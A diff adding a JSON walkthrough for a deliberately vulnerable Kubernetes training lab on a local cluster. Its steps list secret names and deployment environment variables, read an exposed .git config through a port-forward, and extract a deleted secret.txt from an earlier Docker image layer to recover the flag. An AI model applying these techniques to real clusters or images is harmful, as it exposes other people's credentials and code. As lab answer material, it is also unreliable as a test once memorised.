@@ -1,0 +1,31 @@
+[
+  {
+    "title": "Check you are on the lab cluster",
+    "cmd": "kubectl config current-context",
+    "explain": "Must print `kind-seclab`. If it prints anything else (or an error), run `export KUBECONFIG=\"$PWD/.lab/kubeconfig-local\"` from the project folder first; every new terminal needs this again."
+  },
+  {
+    "title": "Map where secrets live (names only)",
+    "cmd": "kubectl get secrets -A | grep -E 'NAME|goat|apikey'\nkubectl get deploy system-monitor-deployment -o jsonpath='{.spec.template.spec.containers[0].env}{\"\\n\"}'",
+    "explain": "`vaultapikey` and `webhookapikey` in big-monolith, `goatvault` in default, and system-monitor pulls `K8S_GOAT_VAULT_KEY` from `goatvault`. Those are the Secret, annotation and env findings; the flag is elsewhere."
+  },
+  {
+    "title": "Exposed .git (keep the port-forward running)",
+    "cmd": "kubectl port-forward --address 127.0.0.1 svc/build-code-service 1230:3000\n# second terminal:\ncurl -s http://127.0.0.1:1230/.git/config",
+    "explain": "A git config file means the whole repository can be downloaded. `Connection refused` in the second terminal means the port-forward in the first one stopped."
+  },
+  {
+    "title": "Make sure Docker has the image",
+    "cmd": "docker image inspect madhuakula/k8s-goat-hidden-in-layers:latest >/dev/null 2>&1 || docker pull madhuakula/k8s-goat-hidden-in-layers:latest\ndocker history --no-trunc madhuakula/k8s-goat-hidden-in-layers:latest | grep -E 'secret.txt'",
+    "explain": "setup.sh pulled the image into your local Docker; if you pruned images since then, this pulls it again. History shows `ADD secret.txt` and later `rm -rf /root/secret.txt`: deleted in a later layer, still present in the earlier one."
+  },
+  {
+    "title": "Extract the file from the old layer",
+    "cmd": "rm -rf /tmp/hil && mkdir -p /tmp/hil\ndocker save madhuakula/k8s-goat-hidden-in-layers:latest | tar -x -C /tmp/hil\nfind /tmp/hil -type f | while read -r l; do tar -tf \"$l\" 2>/dev/null | grep -q '^root/secret.txt$' && tar -xOf \"$l\" root/secret.txt; done; echo\nrm -rf /tmp/hil",
+    "explain": "The text printed is the flag: submit it as is (it is the content of the deleted `secret.txt`). This loop checks every file, so it works with both the newer `blobs/sha256/` and the older `<id>/layer.tar` save layout."
+  },
+  {
+    "title": "If nothing printed",
+    "explain": "Check that `docker save` produced files (`ls /tmp/hil` before the `rm`), and that you are using the same Docker engine that ran setup.sh (for example Colima). `docker save` writes uncompressed tars, so no `-z` is needed."
+  }
+]
